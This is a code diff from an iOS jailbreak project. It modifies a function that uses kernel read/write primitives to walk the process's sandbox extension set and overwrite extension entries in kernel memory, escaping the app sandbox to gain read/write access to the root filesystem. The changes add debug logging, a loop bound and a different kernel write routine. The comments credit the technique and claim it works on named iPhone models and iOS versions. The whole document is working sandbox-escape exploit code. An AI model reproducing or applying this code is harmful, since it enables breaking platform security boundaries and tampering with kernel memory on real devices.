@@ -16,20 +16,26 @@
 #import "../kexploit/vnode.h"
 #import "../kexploit/offsets.h"
 #import "sandbox_structs.h"
+#import "../DopamineKRW.h"
+#import "../LogTextView.h"
 
 // The original idea is from https://x.com/CrazyMind90/status/2040484080622465056
 // Kudos to CrazyMind90 for revealing new sbx escape technique!
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
 int patch_sandbox_ext(void) {
-    uint64_t label = proc_get_cred_label(proc_self());
+    uint64_t self = kdy_jb_proc_find(getpid());
+    if (!self) self = proc_self();
+    uint64_t label = proc_get_cred_label(self);
     uint64_t sbx = label_get_sandbox(label);
+    log_user("[SBX] self=0x%llx label=0x%llx sbx=0x%llx\n", self, label, sbx);
     if (!sbx || !is_kaddr_valid(sbx))
         return -1;
 
     struct sandbox_label sbx_lbl = {0};
     kreadbuf(sbx, &sbx_lbl, sizeof(struct sandbox_label));
     uint64_t ext_set_kptr = (uint64_t)sbx_lbl.extension_set;
+    log_user("[SBX] ext_set=0x%llx\n", ext_set_kptr);
     if (!ext_set_kptr || !is_kaddr_valid(ext_set_kptr))
         return -1;
 
@@ -38,7 +44,8 @@ int patch_sandbox_ext(void) {
 
     for (int i = 0; i < 9; i++) {
         uint64_t node_kptr = (uint64_t)ext_set.type_buckets[i];
-        while (node_kptr && is_kaddr_valid(node_kptr)) {
+        int nodes = 0;
+        while (node_kptr && is_kaddr_valid(node_kptr) && nodes++ < 512) {
             struct extension_class_node ext_class_node = {0};
             kreadbuf(node_kptr, &ext_class_node, sizeof(ext_class_node));
 
@@ -47,6 +54,7 @@ int patch_sandbox_ext(void) {
             if (name_ptr && is_kaddr_valid(name_ptr))
                 kreadbuf(name_ptr, name, 255);
 
+            log_user("[SBX] bucket=%d node=0x%llx name=%s\n", i, node_kptr, name);
             if (strstr(name, "com.apple.sandbox.container") != NULL ||
                 strstr(name, "com.apple.app-sandbox.read") != NULL) {
                 uint64_t ext_kptr = (uint64_t)ext_class_node.ext_list_head;
@@ -72,7 +80,7 @@ int patch_sandbox_ext(void) {
                 uint8_t cn_buf[0x20];
                 kreadbuf(node_kptr, cn_buf, 0x20);
                 *(uint64_t *)(cn_buf + offsetof(struct extension_class_node, class_name)) = path_buf + 2;
-                kwrite_zone_element(node_kptr, cn_buf, 0x20);
+                kwritebuf(node_kptr, cn_buf, 0x20);
 
                 kwrite64(ext_kptr + offsetof(struct extension, path_len), 1);
                 kwrite8(ext_kptr + offsetof(struct extension, file.consumed), 1);
